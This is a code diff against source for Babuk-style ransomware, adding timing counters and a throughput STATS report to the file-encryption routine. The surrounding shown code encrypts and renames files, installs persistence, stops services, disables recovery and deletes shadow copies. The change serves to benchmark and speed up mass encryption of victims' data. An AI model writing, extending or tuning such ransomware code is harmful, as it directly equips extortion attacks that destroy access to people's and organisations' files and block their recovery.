@@ -104,6 +104,11 @@ static QUEUE que_f;
 static QUEUE que_h;
 static QUEUE que_p;
 static BOOL debug_mode = 0;
+static LONGLONG g_qfreq = 0;
+static LONGLONG g_t0 = 0;
+static volatile __int64 g_bytes = 0;
+static volatile LONG g_files = 0;
+static volatile __int64 g_busy = 0;
 
 static HCRYPTPROV hProv = 0;
 
@@ -206,12 +211,13 @@ static BOOL _enc_range(HANDLE h, ECRYPT_ctx* c, BYTE* b0, BYTE* b1, OVERLAPPED* 
         cur ^= 1; curLen = nl;
     }
 }
-void _encrypt_file(WCHAR* filePath) {
+DWORDLONG _encrypt_file(WCHAR* filePath) {
     const uint8_t basepoint[32] = { 9 };
 
     BOOL tryToUnlock = TRUE;
     LARGE_INTEGER fileSize;
-    LARGE_INTEGER fileOffset;
+    LARGE_INTEGER t0, t1;
+    DWORDLONG done = 0;
 
     ECRYPT_ctx ctx;
 
@@ -224,6 +230,7 @@ void _encrypt_file(WCHAR* filePath) {
     babuk_meta.flag4 = 0x2121584f424f4b;
 
     SetFileAttributesW(filePath, FILE_ATTRIBUTE_NORMAL);
+    if (g_qfreq) QueryPerformanceCounter(&t0);
 
     if (WCHAR* newName = (WCHAR*)_halloc((lstrlenW(filePath) + 7) * sizeof(WCHAR))) {
         lstrcpyW(newName, filePath);
@@ -304,6 +311,7 @@ void _encrypt_file(WCHAR* filePath) {
                             CloseHandle(mo.hEvent);
                         }
                     }
+                    if (writeOk) done = (DWORDLONG)fileSize.QuadPart;
 
                     _hfree(ioBuffer);
                 }
@@ -398,6 +406,15 @@ void _encrypt_file(WCHAR* filePath) {
             _hfree(strTo);
         }
     }
+    if (g_qfreq) {
+        QueryPerformanceCounter(&t1);
+        InterlockedAdd64(&g_busy, (t1.QuadPart - t0.QuadPart) * 1000000 / g_qfreq);
+        if (done) {
+            InterlockedAdd64(&g_bytes, (LONGLONG)done);
+            InterlockedIncrement(&g_files);
+        }
+    }
+    return done;
 }
 
 static BOOL _has_ci(const WCHAR* s, const WCHAR* n) {
@@ -694,6 +711,8 @@ void entry() {
 
             _dbg_initialize(logFile);
             debug_mode = 1;
+            QueryPerformanceFrequency((LARGE_INTEGER*)&g_qfreq);
+            QueryPerformanceCounter((LARGE_INTEGER*)&g_t0);
         }
 
         if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } if (!argz_option(argc, argv, L"nopersist")) _install_persistence(); _stop_services(); _kill_recovery();
@@ -818,6 +837,20 @@ void entry() {
                 _que_push(&que_f, 0, TRUE);
             }
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hF_Threads, TRUE, INFINITE);
+            if (g_qfreq) {
+                LARGE_INTEGER t1; QueryPerformanceCounter(&t1);
+                LONGLONG wallms = (t1.QuadPart - g_t0) * 1000 / g_qfreq;
+                LONGLONG busyms = g_busy / 1000;
+                DWORD mb100 = (DWORD)((g_bytes / 1048576) * 100 + ((g_bytes % 1048576) * 100 / 1048576));
+                DWORD eff100 = wallms ? (DWORD)((LONGLONG)mb100 * 1000 / wallms) : 0;
+                DWORD bsy100 = busyms ? (DWORD)((LONGLONG)mb100 * 1000 / busyms) : 0;
+                CHAR sb[256];
+                wsprintfA(sb, "STATS files=%u MB=%u.%02u wall=%ums busy=%ums eff=%u.%02uMB/s busy=%u.%02uMB/s thr=%u io=%uK",
+                    (DWORD)g_files, mb100 / 100, mb100 % 100, (DWORD)wallms, (DWORD)busyms,
+                    eff100 / 100, eff100 % 100, bsy100 / 100, bsy100 % 100,
+                    (DWORD)dwNumberOfThreadsDivideBy2, (DWORD)(g_io / 1024));
+                _dbg_report(sb, "", 0);
+            }
 
             _remove_shadows();
             for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
